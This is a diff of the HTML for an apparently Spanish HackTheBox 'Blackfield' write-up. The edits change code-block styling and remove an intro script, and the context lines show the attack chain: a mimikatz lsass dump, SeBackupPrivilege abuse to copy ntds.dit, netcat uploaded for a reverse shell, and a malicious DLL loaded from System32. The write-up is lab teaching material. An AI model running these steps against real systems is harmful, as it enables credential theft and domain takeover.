@@ -2,7 +2,6 @@
 <html>
   <head>
   <meta charset="utf-8">
-  <script>try{if(sessionStorage.getItem("intro-vista"))document.documentElement.classList.add("sin-intro");sessionStorage.setItem("intro-vista","1")}catch(e){}</script>
   <meta name="viewport" content="width=device-width initial-scale=1" />
   <meta http-equiv="X-UA-Compatible" content="IE=edge">
   <meta name="robots" content="noindex">
@@ -452,7 +451,7 @@ Archive:  lsass.zip
 <a href="/hackthebox/blackfield/3.png" target="_blank"><div><p><img src="/hackthebox/blackfield/3.png"></p></div></a>
 
 <p class="plain-text">Al dumpear los <code class="language-plaintext highlighter-rouge">logons</code> encontramos varias credenciales, entre ellas las de <code class="language-plaintext highlighter-rouge">svc_backup</code>, esta autenticación nos muestra su hash <code class="language-plaintext highlighter-rouge">NTLM</code> en el dominio</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">mimikatz # sekurlsa::minidump lsass.DMP
 Switch to MINIDUMP : 'lsass.DMP'
 
@@ -557,7 +556,7 @@ PS C:\Users\svc_backup\Documents></span>
 <br><h3 class="post-title">Shell - Administrator</h3><br>
 
 <p class="plain-text">Mirando los privilegios del usuario svc_backup encontramos <code class="language-plaintext highlighter-rouge">SeBackupPrivilege</code>, la explitación de este privilegio es exactamente igual que en el endgame <a href="/endgames/xen/#flag6">XEN</a></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\svc_backup\Documents> </span><span class="am">whoami</span><span class="p"> /priv
 
 PRIVILEGES INFORMATION
@@ -586,7 +585,7 @@ expose %xyz% X: </span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Haciendo uso de la función <code class="language-plaintext highlighter-rouge">upload</code> de evil-winrm podemos subir este archivo <code class="language-plaintext highlighter-rouge">txt</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\ProgramData> </span><span class="am">upload </span><span class="p">cmd.txt
 </span><span class="az">
 Info: Uploading cmd.txt to C:\ProgramData\cmd.txt  
@@ -599,7 +598,7 @@ PS C:\ProgramData></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Ahora con <code class="language-plaintext highlighter-rouge">diskshadow</code> indicamos con el parametro <code class="language-plaintext highlighter-rouge">/s</code> el archivo txt con los comandos, al ejecutarlos creara la copia <code class="language-plaintext highlighter-rouge">shadow</code> y podremos acceder desde <code class="language-plaintext highlighter-rouge">X:</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\ProgramData> </span><span class="am">diskshadow</span><span class="p"> /s cmd.txt
 Microsoft DiskShadow version 1.0
 Copyright (C) 2013 Microsoft Corporation
@@ -635,7 +634,7 @@ PS C:\ProgramData></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Con la función <code class="language-plaintext highlighter-rouge">upload</code> incluida en <code class="language-plaintext highlighter-rouge">evil-winrm</code> podemos subir un par de <a href="https://github.com/giuliano108/SeBackupPrivilege/tree/master/SeBackupPrivilegeCmdLets/bin/Debug">dlls</a> que nos ayudaran a explotar este <code class="language-plaintext highlighter-rouge">privilegio</code>, después los importamos como <code class="language-plaintext highlighter-rouge">modulos</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\ProgramData> </span><span class="am">upload </span><span class="p">SeBackupPrivilegeUtils.dll
 </span><span class="az">
 Info: Uploading SeBackupPrivilegeUtils.dll to C:\ProgramData\SeBackupPrivilegeUtils.dll  
@@ -658,7 +657,7 @@ PS C:\ProgramData></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Ahora copiamos los archivos <code class="language-plaintext highlighter-rouge">ntds.dit</code> que contiene los <code class="language-plaintext highlighter-rouge">hashes</code> de todos los usuarios del dominio y <code class="language-plaintext highlighter-rouge">SYSTEM</code> de la copia creada accediendo desde la unidad <code class="language-plaintext highlighter-rouge">X:</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\ProgramData> </span><span class="am">Copy-FileSeBackupPrivilege </span><span class="p">X:\Windows\NTDS\ntds.dit ntds.dit
 PS C:\ProgramData> </span><span class="am">Copy-FileSeBackupPrivilege </span><span class="p">X:\Windows\System32\Config\SYSTEM SYSTEM  
 PS C:\ProgramData></span>
@@ -726,7 +725,7 @@ PS C:\Users\Administrator\Documents></span>
 <a href="/hackthebox/blackfield/2.png" target="_blank"><div><p><img src="/hackthebox/blackfield/2.png"></p></div></a>
 
 <p class="plain-text">Hay diferentes formas de explotarlo, iniciaremos subiendo el tipico <code class="language-plaintext highlighter-rouge">netcat.exe</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\svc_backup\Documents> </span><span class="am">upload </span><span class="p">netcat.exe C:\ProgramData  
 </span><span class="az">
 Info: Uploading netcat.exe to C:\ProgramData\netcat.exe
@@ -739,7 +738,7 @@ PS C:\Users\svc_backup\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Ahora mediante un programa en <code class="language-plaintext highlighter-rouge">C</code> podemos hacer que como proceso ejecute con <code class="language-plaintext highlighter-rouge">WinExec</code> el <code class="language-plaintext highlighter-rouge">netcat.exe</code> que subimos para asi enviarnos una <code class="language-plaintext highlighter-rouge">shell</code> a nuestro host</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="c"><div class="highlight"><pre class="highlight">
 <code><span class="o">#include </span><span class="s">&ltwindows.h>
 </span><span class="o">#include </span><span class="s">&ltstdio.h>
 </span><span class="o">#include </span><span class="s">&ltstdlib.h>
@@ -769,7 +768,7 @@ PS C:\Users\svc_backup\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Creamos un directorio <code class="language-plaintext highlighter-rouge">dll</code> y dentro de el subimos el dll malicioso que creamos</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\svc_backup\Documents> </span><span class="am">mkdir </span><span class="p">dll
 
     Directory: C:\Users\svc_backup\Documents
@@ -790,7 +789,7 @@ PS C:\Users\svc_backup\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Usando <code class="language-plaintext highlighter-rouge">robocopy</code> podremos aprovechar los <code class="language-plaintext highlighter-rouge">privilegios</code> y copiar los archivos <code class="language-plaintext highlighter-rouge">dll</code> dentro del directorio dll a el directorio <code class="language-plaintext highlighter-rouge">C:\Windows\System32</code> con el resto de dlls</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\svc_backup\Documents> </span><span class="am">robocopy</span><span class="p"> /b dll C:\Windows\System32
 
 -------------------------------------------------------------------------------  
@@ -834,7 +833,7 @@ PS C:\Users\svc_backup\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">También subiremos <a href="https://github.com/itm4n/UsoDllLoader">UsoDllLoader</a> para poder cargar los dlls incluido el nuestro</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\svc_backup\Documents> </span><span class="am">upload </span><span class="p">UsoDllLoader.exe
 </span><span class="az">
 Info: Uploading UsoDllLoader.exe to C:\Users\svc_backup\Documents\UsoDllLoader.exe  
@@ -847,7 +846,7 @@ PS C:\Users\svc_backup\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Al ejecutar el <code class="language-plaintext highlighter-rouge">exe</code> este carga los dlls y aunque nos da multiples <code class="language-plaintext highlighter-rouge">errores</code> podemos omitirlos ya que es porque realmente este no es el uso para el que fue diseñado</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\svc_backup\Documents> </span><span class="am">.\UsoDllLoader.exe</span><span class="p">
 [*] Using UpdateOrchestrator->StartScan()
     |__ Creating instance of 'UpdateSessionOrchestrator'... Done.  
